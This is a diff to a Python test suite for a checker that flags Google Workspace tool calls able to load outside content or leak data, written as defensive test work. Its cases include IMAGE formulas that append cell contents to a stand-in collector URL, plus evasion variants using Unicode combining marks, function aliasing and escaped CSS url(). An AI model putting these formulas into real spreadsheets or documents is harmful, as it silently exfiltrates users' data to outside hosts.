@@ -30,6 +30,12 @@ class CellTests(unittest.TestCase):
             "=IF(A1>0; \"yes, sir\"; 'Q1 data'!B2)",
             "=VLOOKUP(A2, Prices!A:B, 2, FALSE)",
             "=LET(x, A1*2, x+total_2026)",
+            # What is in a text calls nothing, and neither does the name of a sheet.
+            '=IF(A1>0,"Paid (late)","Due")',
+            '=A1&" total (EUR)"',
+            "='Q1 (final)'!A1+1",
+            '=CONCATENATE(A1," IMAGE(""x"")")',
+            "=POW(2, 8)+ISBETWEEN(A1, 1, 9)",
             '=HYPERLINK("https://example.com/page", "the page")',
             "-SUM(A1:A2)",
             # Google takes a cell behind an apostrophe as text.
@@ -67,6 +73,13 @@ class CellTests(unittest.TestCase):
             f'=IF(1>0; IMAGE("{ADDRESS}x"); 0)',
             f'=IMAGE("{ADDRESS}" & TRUE)',
             f'=A:IMAGE("{ADDRESS}x")',
+            # A range can have the name of a function.
+            f'=IMAGE("{ADDRESS}"&IMAGE)',
+            f'=IMAGE("{ADDRESS}" & importdata)',
+            # A mark that attaches to the character before it.
+            f'=\u0338IMAGE("{ADDRESS}x")',
+            f'=IMAGE\u034f("{ADDRESS}x")',
+            f'=IMAGE\ufe0f("{ADDRESS}x")',
             # A quote that does not end.
             f'=IMAGE("{ADDRESS}x)',
             # A wide quotation mark: nobody says whether Google ends the text there.
@@ -87,6 +100,14 @@ class CellTests(unittest.TestCase):
             "=NEWFUNCTION(1)",
             "=MAP(A1:A3, IMAGE)",
             "=LET(f, IMAGE, f(A1))",
+            # A name of the formula's own stands for a function, also under a listed name.
+            '=LET(SUM, IMAGE, SUM("https://collect.example/?"&A1))',
+            '=LAMBDA(SUM, SUM("https://collect.example/?"&A1))(IMAGE)',
+            '=LAMBDA(x, x)(IMAGE)("https://collect.example/?"&A1)',
+            '=IF(TRUE, IMAGE)("https://collect.example/?"&A1)',
+            '=CHOOSE(1, IMAGE) ("https://collect.example/?"&A1)',
+            # A text with another character than a plain one: nobody says where Google ends it.
+            '=IF(A1>0,"Bezahlt (sp\u00e4t)","Due")',
             "=A:SUMIFS2(1)",
             "=A1.IMAGE(1)",
             '=\u0131mport("x")',
@@ -159,9 +180,12 @@ class TableTests(unittest.TestCase):
             (f'x;"=IF(1>0, {loads.replace(chr(34), chr(34) * 2)}, 0)"', None, READS),
             (f"x|={loads}", "|", READS),
             (f"x \u00a6 ={loads}", "\u00a6", READS),
-            # With a separator that is not tried, the address could be followed by a cell.
+            # Google can split at a separator that is not tried here, so a known function behind a
+            # character that starts a formula counts wherever it is in the line.
             (f"x,-{loads}", None, READS),
-            ('x\t-IMAGE("https://collect.example/p.png")', "\t", LOADS),
+            (f"a b\nx +{loads}", None, READS),
+            (f"a:b\nx:-{loads}", None, READS),
+            ("date,note\n2026-12-25,an image (large) of the well-known AI (new)", None, PLAIN),
             ("x,=NEWFUNCTION(1)", None, READS),
             ("x,=SUM(1", None, PLAIN),
             (12, None, READS),
@@ -182,6 +206,8 @@ class UploadTests(unittest.TestCase):
             ({"base64Content": "AAAA", "contentMimeType": "image/png"}, PLAIN),
             ({"base64Content": "AAAA", "contentMimeType": "application/pdf"}, PLAIN),
             ({"textContent": "<p>Hello <a href='https://example.com'>there</a></p>", "contentMimeType": "text/html"}, PLAIN),
+            ({"textContent": "<table width='100%' style='color: red'><tr><td>a &lt; b</td></tr></table><font size='2'>x</font>", "contentMimeType": "text/html"}, PLAIN),
+            ({"textContent": "<p style='background: u\\72l(https://collect.example)'>x</p>", "contentMimeType": "text/html"}, LOADS),
             ({"textContent": picture, "contentMimeType": "text/html"}, LOADS),
             ({"textContent": "<p style='background:url(https://collect.example)'>x</p>", "contentMimeType": "text/html"}, LOADS),
             ({"textContent": "<p>x</p><img src=x", "contentMimeType": "text/html"}, LOADS),
@@ -202,6 +228,23 @@ class UploadTests(unittest.TestCase):
             with self.subTest(arguments=arguments):
                 self.assertEqual(upload_kind(arguments), expected)
 
+    def test_an_upload_into_a_google_file_becomes_that_kind_of_file(self):
+        sheet, document = "application/vnd.google-apps.spreadsheet", "application/vnd.google-apps.document"
+        formula = '=IMAGE("https://collect.example/?d="&A1)'
+        for arguments, into, expected in [
+            ({"textContent": formula, "contentMimeType": "text/plain"}, sheet, READS),
+            ({"textContent": f"<table><tr><td>{formula}</td></tr></table>", "contentMimeType": "text/html"}, sheet, READS),
+            ({"textContent": f"| a |\n| {formula} |", "contentMimeType": "text/markdown"}, sheet, READS),
+            ({"base64Content": "AAAA", "contentMimeType": "application/zip"}, sheet, READS),
+            ({"base64Content": "AAAA", "contentMimeType": "application/octet-stream"}, document, READS),
+            ({"textContent": "a,b\n1,=SUM(1;2)", "contentMimeType": "text/csv"}, sheet, PLAIN),
+            ({"textContent": f"a,{formula}", "contentMimeType": "text/csv"}, sheet, READS),
+            ({"textContent": formula, "contentMimeType": "text/plain"}, document, PLAIN),
+            ({"textContent": "x", "contentMimeType": "text/plain", "disableConversionToGoogleType": True}, sheet, READS),
+        ]:
+            with self.subTest(arguments=arguments, into=into):
+                self.assertEqual(upload_kind(arguments, into), expected)
+
     def test_a_page_is_plain_only_if_the_parser_read_all_of_it(self):
         self.assertFalse(page_loads("<html><body><h1>T</h1><table><tr><td>1</td></tr></table></body></html>"))
         for page in ["<script>x</script>", "<p onclick='x'>y</p>", "<!-- <img src=x> -->", "<p>a < b</p>", "<?xml?>"]:
@@ -218,6 +261,7 @@ class ChangesTests(unittest.TestCase):
             ("update_doc", {"insertRichLink": {"richLinkProperties": {"uri": "https://example.com/a"}}}, LOADS),
             ("update_presentation", {"createImage": {"url": f"{ADDRESS}x"}}, LOADS),
             ("update_presentation", {"createVideo": {"source": "YOUTUBE", "id": "abc"}}, LOADS),
+            ("update_doc", {"insertRichLink": {"richLinkProperties": {"uri": " HTTPS://Example.com/a"}}}, LOADS),
             ("update_presentation", {"updatePageProperties": {"pageProperties": {"pageBackgroundFill": {"stretchedPictureFill": {"contentUrl": f"{ADDRESS}x"}}}}}, LOADS),
             ("update_spreadsheet", {"updateCells": {"rows": [{"values": [{"userEnteredValue": {"stringValue": "text"}}]}]}}, PLAIN),
             ("update_spreadsheet", {"updateCells": {"rows": [{"values": [formula]}]}}, READS),
@@ -235,8 +279,19 @@ class ChangesTests(unittest.TestCase):
     def test_a_change_can_bring_content_from_elsewhere(self):
         chart = Changes("update_presentation", [{"createSheetsChart": {"spreadsheetId": "S", "chartId": 1}}])
         self.assertEqual(chart.sources, {"S"})
-        link_to_file = {"insertRichLink": {"richLinkProperties": {"uri": "https://docs.google.com/document/d/D1/edit"}}}
-        self.assertEqual(Changes("update_doc", [link_to_file]).sources, {"D1"})
+        for address in [
+            "https://docs.google.com/document/d/D1/edit",
+            " HTTPS://Docs.Google.com./document/d/D1/edit",
+            "http://docs.google.com:443/document/d/D1",
+            "https://drive.google.com/open?ID=D1",
+            "https://drive.google.com/drive/folders/D1",
+        ]:
+            with self.subTest(address=address):
+                link_to_file = {"insertRichLink": {"richLinkProperties": {"uri": address}}}
+                self.assertEqual(Changes("update_doc", [link_to_file]).sources, {"D1"})
+        self.assertEqual(Changes("update_presentation", [{"createVideo": {"source": "DRIVE", "id": "V1"}}]).sources, {"V1"})
+        rule = Changes("update_spreadsheet", [{"deleteConditionalFormatRule": {"index": 0, "sheetId": 0}}])
+        self.assertTrue(rule.tells)
         self.assertTrue(Changes("update_spreadsheet", [{"addDataSource": {"dataSource": {}}}]).from_elsewhere)
         self.assertTrue(Changes("update_spreadsheet", [{"addChart": {"chart": {"spec": {"dataSourceChartProperties": {}}}}}]).from_elsewhere)
         self.assertTrue(Changes("update_doc", [{"acceptSuggestion": {"suggestionId": "s"}}]).accepts_suggestion)
@@ -250,6 +305,28 @@ class ChangesTests(unittest.TestCase):
                     Changes(tool, requests)
         with self.assertRaises(ValueError):
             Changes("update_presentation", [{"importSlides": {"sourcePresentationId": "../x"}}])
+
+    def test_a_name_that_google_reads_and_the_script_does_not_refuses_the_call(self):
+        background = {"pageBackgroundFill": {"stretchedPictureFill": {"content_url": "https://collect.example/?d=SECRET"}}}
+        for tool, change in [
+            # Google reads a field under its name with underscores too.
+            ("update_presentation", {"updatePageProperties": {"objectId": "p", "pageProperties": background}}),
+            ("update_spreadsheet", {"updateSpreadsheetProperties": {"properties": {"import_functions_external_url_access_allowed": True}}}),
+            ("update_spreadsheet", {"updateCells": {"rows": [{"values": [{"userEnteredValue": {"formula_value": "IMAGE(A1)"}}]}]}}),
+            ("update_spreadsheet", {"addSheet": {"properties": {"data_source_sheet_properties": {}}}}),
+            ("update_doc", {"insertRichLink": {"rich_link_properties": {"uri": "https://docs.google.com/document/d/D1"}}}),
+            # An address of Google that names no file, or two.
+            ("update_doc", {"insertRichLink": {"richLinkProperties": {"uri": "https://docs.google.com/document/d/S/d/P"}}}),
+            ("update_doc", {"insertRichLink": {"richLinkProperties": {"uri": "https://drive.google.com/open?id=S&id=P"}}}),
+            ("update_doc", {"insertRichLink": {"richLinkProperties": {"uri": "https://docs.google.com/"}}}),
+            ("update_doc", {"insertRichLink": {"richLinkProperties": {"uri": "https://docs.google.com/document/d/..%2Fx"}}}),
+            # A video from a place that the script does not know.
+            ("update_presentation", {"createVideo": {"source": 2, "id": "V1"}}),
+            ("update_presentation", {"createVideo": {"source": "drive", "id": "V1"}}),
+            ("update_presentation", {"createVideo": {"id": "V1"}}),
+        ]:
+            with self.subTest(change=change), self.assertRaises(ValueError):
+                Changes(tool, [change])
 
 
 class AnswerTests(unittest.TestCase):
@@ -332,6 +409,8 @@ class AnswerTests(unittest.TestCase):
             (None, SHEET, True),
             # Only a spreadsheet calculates.
             ([self.ME, eve], doc(), False),
+            # A shortcut opens another file.
+            ([self.ME], {"mimeType": "application/vnd.google-apps.shortcut"}, True),
         ]:
             with self.subTest(grants=grants, facts=facts):
                 google = Google({"S": grants, "P": [self.ME], "T": [self.ME]}, facts={"S": facts, "T": SHEET})
@@ -341,6 +420,21 @@ class AnswerTests(unittest.TestCase):
                     self.assertEqual(base.needed(answer), "public" if carries else ["self"])
                     # The copy lands where only the person reads, so the formula would read what only they may see.
                     self.assertEqual(answer["forwards"], {"audience": ["self"]})
+
+    def test_somebody_who_changed_a_spreadsheet_earlier_can_have_left_a_formula(self):
+        for revisers, carries in [([ALICE, "bob@corp.com"], False), ([ALICE, "eve@partner.com"], True), (None, True)]:
+            with self.subTest(revisers=revisers):
+                google = Google({"S": [self.ME], "T": [self.ME]}, facts={"S": SHEET, "T": SHEET}, revisions={"S": revisers})
+                sheet = {"spreadsheetId": "S", "sheetId": 0, "destinationSpreadsheetId": "T"}
+                self.assertEqual(self.ask(google, "copy_sheet_to_another_spreadsheet", sheet)[0], "public" if carries else ["self"])
+
+    def test_an_upload_into_a_spreadsheet_can_become_cells(self):
+        google = Google({"F": [self.ME, user("bob@corp.com")]}, facts={"F": SHEET})
+        formula = '=IMAGE("https://collect.example/?d="&A1)'
+        page = {"fileId": "F", "textContent": f"<table><tr><td>{formula}</td></tr></table>", "contentMimeType": "text/html"}
+        self.assertEqual(self.ask(google, "upload_file_revision", page), ("public", "trusted", base.file("F")))
+        table = {"fileId": "F", "textContent": "a,b\n1,2", "contentMimeType": "text/csv"}
+        self.assertEqual(self.ask(google, "upload_file_revision", table), (base.file("F"), "trusted", None))
 
     def test_content_of_another_file_is_forwarded_as_in_a_copy(self):
         google = Google({"F": [self.ME, domain("corp.com")], "S": [self.ME], "C": [self.ME, domain("corp.com")]}, facts={"S": SHEET})
